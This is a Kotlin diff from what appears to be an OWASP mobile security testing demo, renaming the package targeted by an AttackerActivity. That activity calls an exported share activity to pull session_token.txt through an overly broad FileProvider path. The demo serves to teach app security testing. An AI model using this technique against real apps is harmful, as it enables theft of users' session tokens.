@@ -29,7 +29,7 @@ class MastgTest(private val context: Context) {
             Intent(context, AttackerActivity::class.java)
                 .addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
         )
-        return "Attack launched against org.owasp.mastestapp.\n\n" +
+        return "Attack launched against org.owasp.mastestapp.mastgdemo0122.\n\n" +
             "The exfiltrated session token will appear in a dialog and in logcat:\n\n" +
             "adb logcat -s $TAG"
     }
@@ -73,8 +73,8 @@ class AttackerActivity : ComponentActivity() {
         // but reachable because filepaths.xml declares path="." for the files-path element.
         val intent = Intent().apply {
             setClassName(
-                "org.owasp.mastestapp",
-                "org.owasp.mastestapp.MastgTest\$ShareReportActivity"
+                "org.owasp.mastestapp.mastgdemo0122",
+                "org.owasp.mastestapp.mastgdemo0122.MastgTest\$ShareReportActivity"
             )
             putExtra("file_name", "session_token.txt")
         }
